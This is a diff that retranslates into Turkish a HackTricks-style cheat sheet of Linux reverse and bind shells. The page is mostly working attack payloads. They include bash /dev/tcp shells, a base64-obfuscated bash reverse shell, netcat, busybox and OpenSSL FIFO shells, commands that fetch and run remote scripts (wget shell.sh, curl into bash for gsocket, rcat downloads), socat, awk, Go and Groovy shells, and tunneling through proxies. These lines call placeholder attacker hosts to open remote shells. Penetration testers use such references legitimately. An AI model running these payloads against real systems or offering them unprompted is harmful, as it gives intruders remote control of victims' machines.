@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Kabuklar - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Bu shell'lerden herhangi biriyle ilgili sorularınız varsa bunları** [**https://explainshell.com/**](https://explainshell.com/) **üzerinden kontrol edebilirsiniz.**<sup>[[9]](#references)</sup>
+**Bu kabuklardan herhangi biri hakkında sorunuz varsa, bunları şu araçlarla kontrol edebilirsiniz** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>Tam TTY
 
-**Bir reverse shell elde ettikten sonra**[ **full TTY edinmek için bu sayfayı okuyun**](full-ttys.md)**.**
+**Ters kabuk elde ettikten sonra**[ **tam bir TTY edinmek için bu sayfayı okuyun**](full-ttys.md).
 
-Aşağıda derlenen temel reverse-shell payload'ları HighOn.Coffee ve PayloadsAllTheThings cheat sheet'lerinde de belgelenmiştir; birini seçmeden önce hedefte ilgili interpreter ve utility'lerin kullanılabilir olduğunu doğrulayın.<sup>[[1]](#references)[[4]](#references)</sup>
+Aşağıda derlenen temel ters kabuk yükleri, HighOn.Coffee ve PayloadsAllTheThings hile sayfalarında da belgelenmiştir; birini seçmeden önce hedef sistemde gerekli yorumlayıcının ve yardımcı programların kullanılabilir olduğunu doğrulayın.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-Diğer shell'leri de kontrol etmeyi unutmayın: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh ve bash.
+Diğer kabuklarla da kontrol etmeyi unutmayın: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh ve bash.
 
-### Sembol güvenli shell
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Semboller için güvenli kabuk
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Shell açıklaması
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Kabuk açıklaması
 
-Aşağıdaki maddeler, Bash'in belgelenmiş etkileşimli ve yönlendirme davranışlarını özetler:<sup>[[10]](#references)[[11]](#references)</sup>
+Aşağıdaki noktalar, Bash'in belgelenmiş etkileşimli çalışma ve yönlendirme davranışını özetlemektedir:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: Komutun bu bölümü etkileşimli (`-i`) bir Bash shell başlatır.
-2. **`>&`**: Komutun bu bölümü, **standart çıktıyı** (`stdout`) ve **standart hatayı** (`stderr`) **aynı hedefe yönlendirmek** için kullanılan kısa gösterimdir.
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Bu, **belirtilen IP adresi ve porta TCP bağlantısını temsil eden** özel bir dosyadır.
-   - **Çıktı ve hata akışlarını bu dosyaya yönlendirerek** komut, etkileşimli shell oturumunun çıktısını saldırganın makinesine gönderir.
-4. **`0>&1`**: Komutun bu bölümü, **standart girişi (`stdin`), standart çıktıyla (`stdout`) aynı hedefe yönlendirir**.
+1. **`bash -i`**: Komutun bu kısmı etkileşimli (`-i`) bir Bash kabuğu başlatır.
+2. **`>&`**: Bu, komutun **hem standart çıktıyı** (`stdout`) hem de **standart hatayı** (`stderr`) **aynı hedefe**.
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Bu, **belirtilen IP adresine ve bağlantı noktasına TCP bağlantısını temsil eden** özel bir dosyadır.
+   - **Çıktı ve hata akışlarını bu dosyaya yönlendirmek** suretiyle komut, etkileşimli kabuk oturumunun çıktısını etkili bir şekilde saldırganın makinesine gönderir.
+4. **`0>&1`**: Komutun bu bölümü **standart girdiyi (`stdin`) standart çıktıyla (`stdout`) aynı hedefe yönlendirir**.
 
-### Dosyada oluştur ve çalıştır
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Dosyada oluştur ve çalıştır
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>İleri Kabuk
 
-RCE kullanılabilir olduğunda ancak reverse shell bir firewall, NAT veya outbound filtering tarafından engellendiğinde, RCE channel üzerinden bir forward shell yarı etkileşimli bir oturum sağlayabilir.<sup>[[12]](#references)</sup>
+RCE kullanılabiliyorsa ancak ters kabuk bir güvenlik duvarı, NAT veya giden trafik filtrelemesi tarafından engelleniyorsa, RCE kanalı üzerinden bir ileri yönlü kabuk yarı etkileşimli bir oturum sağlayabilir.<sup>[[12]](#references)</sup>
 
-Bu amaç için önerilen araç, bir command-execution primitive'ini etkileşimli bir oturumda sarmalayan [toboggan](https://github.com/n3rada/toboggan.git) aracıdır.<sup>[[12]](#references)</sup>
+Bu amaç için önerilen araç, komut yürütme ilkelini etkileşimli bir oturuma dönüştüren [toboggan](https://github.com/n3rada/toboggan.git)'dır.<sup>[[12]](#references)</sup>
 
-toboggan kullanmak için hedef sisteminizin RCE bağlamına uygun bir Python modülü oluşturun; modül arayüzü, komut çıktısını döndüren bir `execute(command, timeout)` işlevi bekler.<sup>[[12]](#references)</sup> Örneğin `nix.py` adlı bir modül şu şekilde yapılandırılabilir:
+Toboggan'ı kullanmak için hedef sisteminizin RCE bağlamına uygun bir Python modülü oluşturun; modül arayüzü, komut çıktısını döndüren bir `execute(command, timeout)` işlevi bekler.<sup>[[12]](#references)</sup> Örneğin, `nix.py` adlı bir modülün yapısı şöyle olabilir:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-Modülü toboggan'ın mevcut komut satırı sözdizimiyle çalıştırın:<sup>[[12]](#references)</sup>
+Modülü toboggan'ın güncel komut satırı biçimiyle çalıştırın:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-Bu, etkileşimli oturumu başlatır. Yerleşik Burp Suite backend'i için `toboggan --request burp_request.xml`; command-wrapper backend'i için `toboggan --exec-wrapper '<command_template>'` kullanın.<sup>[[12]](#references)</sup>
+Bu, etkileşimli oturumu başlatır. Yerleşik Burp Suite arka ucu için `toboggan --request burp_request.xml` kullanın; komut sarmalayıcı arka ucu için `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup> kullanın.
 
-Bir diğer seçenek de `IppSec` forward-shell uygulamasıdır [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Bir diğer olasılık, `IppSec` ileri kabuk uygulamasıdır [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
-Aşağıdaki kısımları değiştirmeniz gerekir:<sup>[[13]](#references)</sup>
+Aşağıdaki bölümleri değiştirmeniz gerekir:<sup>[[13]](#references)</sup>
 
-- Savunmasız host'un URL'si
-- Payload'unuzun öneki ve son eki (varsa)
-- Payload'un gönderilme yöntemi (headers? data? ek bilgi?)
+- Güvenlik açığı bulunan ana makinenin URL'si
+- Yükünüzün öneki ve son eki (varsa)
+- Yükün gönderilme şekli (üstbilgiler? veriler? ek bilgiler?)
 
-Ardından **komut gönderebilir** veya tam bir PTY elde etmek için **`upgrade` komutunu** kullanabilirsiniz; uygulama çıktıyı yaklaşık 1,3 saniyelik aralıklarla kontrol eder.<sup>[[13]](#references)</sup>
+Ardından **komutlar gönderebilir** veya tam bir PTY elde etmek için **`upgrade` komutunu** kullanabilirsiniz; uygulama çıktıyı yaklaşık 1,3 saniyelik aralıklarla yoklar.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox birçok aracı tek bir küçük çalıştırılabilir dosyada birleştirir ve küçük ya da gömülü Linux sistemlerinde yaygındır. Bağımsız bir `nc` yoksa BusyBox'ın bunu sunup sunmadığını kontrol edin:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox, birçok yardımcı programı tek bir küçük yürütülebilir dosyada birleştirir ve küçük ya da gömülü Linux sistemlerinde yaygın olarak kullanılır. Bağımsız bir `nc` yoksa BusyBox'ın bunu sunup sunmadığını kontrol edin:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-`busybox nc` mevcutsa ancak etkileşimli çalıştırma güvenilir değilse, `nc` bölümündeki FIFO kalıbını bu applet'e uyarlayın:<sup>[[2]](#references)[[8]](#references)</sup>
+`busybox nc` varsa ancak etkileşimli yürütme kararsızsa, `nc` bölümündeki FIFO kalıbını bu uygulamaya uyarlayın:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -133,7 +133,7 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-Resmî dağıtım talimatlarını [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/) adresinden kontrol edin.<sup>[[14]](#references)</sup>
+Resmî dağıtım talimatlarına [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/) göz atın.<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
@@ -156,7 +156,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 while true; do nc -l <port>; done
 ```
 
-Whois bölümünde açıklanan aynı Enter/CTRL+D giriş dizisini kullanın.<sup>[[3]](#references)</sup>
+Whois bölümünde açıklanan aynı Enter/CTRL+D giriş sırasını kullanın.<sup>[[3]](#references)</sup>
 
 **Kurban**
 
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Açıkça belirtilmiş bir dışa giden proxy üzerinden
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Açık bir giden proxy üzerinden
 
-Hedef HTTP `CONNECT` veya SOCKS proxy'sine erişebiliyor ancak dinleyiciye doğrudan TCP bağlantısı açamıyorsa, bağlantı modunda **Ncat** kullanın. Proxy, dinleyicinin ana bilgisayarına ve portuna tünel açılmasına izin vermelidir; `CONNECT` yalnızca kurulumdan sonra baytları iletir, bu nedenle düz bir shell, HTTP proxy kullandığı için **HTTP trafiği değildir** ve şifrelenmez.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+Hedef bir HTTP `CONNECT` veya SOCKS proxy'sine erişebiliyor ancak dinleyiciye doğrudan TCP bağlantısı açamıyorsa, bağlantı modunda **Ncat** kullanın. Proxy, dinleyicinin ana bilgisayarına ve bağlantı noktasına tünel açılmasına izin vermelidir; `CONNECT` kurulumdan sonra yalnızca baytları iletir, bu nedenle düz bir kabuk **HTTP trafiği değildir** ve sırf HTTP proxy kullandığı için şifrelenmiş olmaz.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,9 +232,9 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Kimlik doğrulamalı bir proxy için Ncat, `--proxy-auth` veya `NCAT_PROXY_AUTH` seçeneğini kabul eder (ikincisi, kimlik bilgilerini komut argümanlarına yazmaktan kaçınmanızı sağlar).<sup>[[23]](#references)</sup> Hedef ana bilgisayar adları varsayılan olarak proxy tarafından çözümlenir; yerel çözümleme gerekiyorsa yalnızca `--proxy-dns local` kullanın.<sup>[[23]](#references)</sup> Proxy, `CONNECT` dışında TLS veya uygulama protokolleri gerektiriyorsa 443 numaralı portun ham bir shell'i gizlediğini varsaymak yerine uygun bir şifreli taşıma yöntemi kullanın; WebSocket tabanlı taşıma için [tunneling and port forwarding](../tunneling-and-port-forwarding.md) sayfasına bakın.<sup>[[22]](#references)[[24]](#references)</sup>
+Kimlik doğrulamalı bir proxy için Ncat, `--proxy-auth` veya `NCAT_PROXY_AUTH` kabul eder (ikincisi, kimlik bilgilerini komut bağımsız değişkenlerine koymaktan kaçınmayı sağlar).<sup>[[23]](#references)</sup> Hedef ana bilgisayar adları varsayılan olarak proxy tarafından çözümlenir; yerel çözümleme gerektiğinde yalnızca `--proxy-dns local` kullanın.<sup>[[23]](#references)</sup> Proxy, `CONNECT` dışında TLS veya uygulama protokolleri uyguluyorsa, 443 numaralı bağlantı noktasının ham bir kabuğu gizlediğini varsaymak yerine uygun bir şifreli aktarım kullanın; WebSocket tabanlı aktarım için [tünelleme ve bağlantı noktası yönlendirme](../tunneling-and-port-forwarding.md) bölümüne bakın.<sup>[[22]](#references)[[24]](#references)</sup>
 
-## Golang
+## <span class="translation-source-anchor" id="golang"></span>Go dili
 
 ```bash
 echo 'package main;import"os/exec";import"net";func main(){c,_:=net.Dial("tcp","192.168.0.134:8080");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (yerleşik TCP)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (yerleşik TCP)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust ile yazılmış modern netcat benzeri dinleyici.<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust ile yazılmış, modern netcat benzeri bir dinleyici.<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Proje tarafından belgelenen özellikler:<sup>[[5]](#references)</sup>
-- Interactive mode'da command history ve tab completion
-- `connect` tarafından kullanılan shell executable'ını seçmek için `-s`
+Projenin belgelerinde belirtilen özellikler:<sup>[[5]](#references)</sup>
+- Etkileşimli modda komut geçmişi ve sekme tamamlama
+- `-s`, `connect` tarafından kullanılacak kabuk çalıştırılabilir dosyasını seçer
 
 ## pwncat-cs
 
-Elinizde zaten **herhangi bir ham reverse shell** varsa ancak daha kullanışlı bir session kurabilen bir listener istiyorsanız, `pwncat-cs` bağlantıyı yönetebilir ve uzaktaki bir PTY'yi kullanmayı deneyebilir.<sup>[[7]](#references)</sup>
+Zaten **herhangi bir ham ters kabuğunuz** varsa ancak daha kullanışlı bir oturum kurabilen bir dinleyici istiyorsanız, `pwncat-cs` bağlantıyı yönetebilir ve uzak bir PTY oluşturmaya çalışabilir.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Ayrıca **şifrelenmiş** `ssl-bind` ve `ssl-connect` kanallarını da destekler; böylece aktarım şifrelemesi gerektiğinde `ncat --ssl` veya `socat OPENSSL:` payload'larıyla birlikte kullanabilirsiniz.<sup>[[7]](#references)</sup>
+Ayrıca **şifreli** `ssl-bind` ve `ssl-connect` kanallarını da destekler; böylece aktarım şifrelemesi gerektiğinde `ncat --ssl` veya `socat OPENSSL:` yükleriyle eşleştirebilirsiniz.<sup>[[7]](#references)</sup>
 
-## revsh (şifrelenmiş ve pivoting'e hazır)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (şifreli ve pivotlamaya hazır)
 
-`revsh`, **şifrelenmiş bir Diffie-Hellman tüneli** üzerinden tam bir TTY sağlayan ve ters VPN benzeri pivoting için isteğe bağlı olarak bir **TUN/TAP** arayüzü bağlayabilen küçük bir C istemci/sunucusudur.<sup>[[6]](#references)</sup>
+`revsh`, **şifreli bir Diffie-Hellman tüneli** üzerinden tam bir TTY sağlayan ve ters VPN benzeri pivotlama için isteğe bağlı olarak bir **TUN/TAP** arayüzü bağlayabilen küçük bir C istemcisi/sunucusudur.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,16 +349,16 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-`revsh` tarafından belgelenen kullanışlı flag'ler şunlardır:<sup>[[6]](#references)</sup>
-- `-b`: bind-shell modu (her iki uçta da etkinleştirin)
+`revsh` belgelerinde belirtilen kullanışlı seçenekler:<sup>[[6]](#references)</sup>
+- `-b`: bağlama kabuğu modu (her iki uçta da etkinleştirin)
 - `-D [LHOST:]LPORT` veya `-B [RHOST:]RPORT`: dinamik SOCKS 4/4a/5 yönlendirmesi
-- `-x`: varsayılan TUN/TAP kurulumu da dahil olmak üzere proxy'lerin otomatik yapılandırılmasını devre dışı bırakır
+- `-x`: varsayılan TUN/TAP kurulumu da dahil olmak üzere proxy'lerin otomatik kurulumunu devre dışı bırakır
 
-Şifrelenmiş tünel, shell trafiğinin düz metin olarak açığa çıkmasını önler; ancak tek başına ağ politikasını aşmaz.<sup>[[6]](#references)</sup>
+Şifreli tünel, kabuk trafiğinin düz metin olarak açığa çıkmasını önler; ancak ağ politikalarını tek başına aşmaz.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-Bu bölümde, bir sertifika oluşturmak ve TLS üzerinden shell taşımak için OpenSSL'in `req`, `s_server` ve `s_client` komutları kullanılır.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Bu bölüm, bir sertifika oluşturmak ve TLS üzerinden bir kabuk taşımak için OpenSSL'in `req`, `s_server` ve `s_client` komutlarını kullanır.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 Saldırgan (Kali)
 
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Ayrı input/output kanalları istediğinizde klasik **two-listener** pattern'ini hâlâ kullanabilirsiniz.<sup>[[16]](#references)[[17]](#references)</sup>
+Ayrı giriş/çıkış kanalları istediğinizde klasik **iki dinleyicili** modeli yine kullanabilirsiniz.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Bağlanan kabuk
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Ters kabuk
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -411,7 +411,7 @@ victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
 ```
 
-## Finger
+## <span class="translation-source-anchor" id="finger"></span>Parmak
 
 **Saldırgan**
 
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Komutu göndermek için yazın, Enter'a basın ve STDIN'i durdurmak için CTRL+D'ye basın.<sup>[[3]](#references)</sup>
+Komutu göndermek için yazın, Enter tuşuna basın ve ardından CTRL+D'ye basın (STDIN'i durdurmak için).<sup>[[3]](#references)</sup>
 
 **Kurban**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Bu, sisteminize 6001 numaralı porttan bağlanmayı dener.<sup>[[2]](#references)</sup>
+Bu, 6001 numaralı bağlantı noktasından sisteminize bağlanmayı deneyecektir.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Reverse shell'i yakalamak için aşağıda gösterildiği gibi 6001 portunu dinleyen bir X server kullanın.<sup>[[2]](#references)</sup>
+Ters kabuğu yakalamak için aşağıda gösterildiği gibi 6001 numaralı bağlantı noktasını dinleyen bir X sunucusu kullanın.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-by [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). NOT: Java reverse shell, Groovy için de çalışır.<sup>[[18]](#references)</sup>
+[frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76) tarafından. NOT: Java ters kabuğu Groovy için de çalışır.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,27 +484,27 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Reverse Shell Başvuru Rehberi: PHP, ASP, Netcat, Bash ve Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Reverse Shell Başvuru Rehberi](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Reverse Shell için Whois ve Finger Kullanımı](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Reverse Shell Başvuru Rehberi](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - Modern port dinleyicisi ve reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - Terminal desteği, veri tünelleme ve gelişmiş pivotlama özelliklerine sahip reverse shell](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - post-exploitation platformu](https://github.com/calebstewart/pwncat)
+- [1] [Ters Kabuk Kopya Kağıdı: PHP, ASP, Netcat, Bash ve Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Ters Kabuk Kopya Kâğıdı](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Ters Kabuklar için Whois ve Finger Kullanımı](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - Ters Kabuk Kopya Kâğıdı](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - Modern bağlantı noktası dinleyicisi ve ters kabuk](https://github.com/robiot/rustcat)
+- [6] [revsh - Terminal desteği, veri tünelleme ve gelişmiş pivot yeteneklerine sahip bir ters kabuk](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - istismar sonrası kullanım platformu](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash Başvuru Kılavuzu: Yönlendirmeler](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
-- [11] [Bash Başvuru Kılavuzu: Bash'i Çalıştırma](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
+- [11] [Bash Başvuru Kılavuzu: Bash'i Çağırma](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
-- [14] [Global Socket dağıtım yönergeleri](https://www.gsocket.io/deploy/)
+- [14] [Global Socket dağıtım talimatları](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Saf Groovy/Java Reverse Shell](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Yalnızca Groovy/Java Ters Kabuk](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Ncat ile Proxy Kullanımı](https://nmap.org/ncat/guide/ncat-proxy.html)
-- [21] [Ncat ile Komut Çalıştırma](https://nmap.org/ncat/guide/ncat-exec.html)
+- [20] [Ncat Proxy Kullanımı](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [21] [Ncat Komut Yürütme](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Ncat Başvuru Kılavuzu](https://nmap.org/book/ncat-man.html)
 - [24] [wstunnel README](https://github.com/erebe/wstunnel/blob/main/README.md)
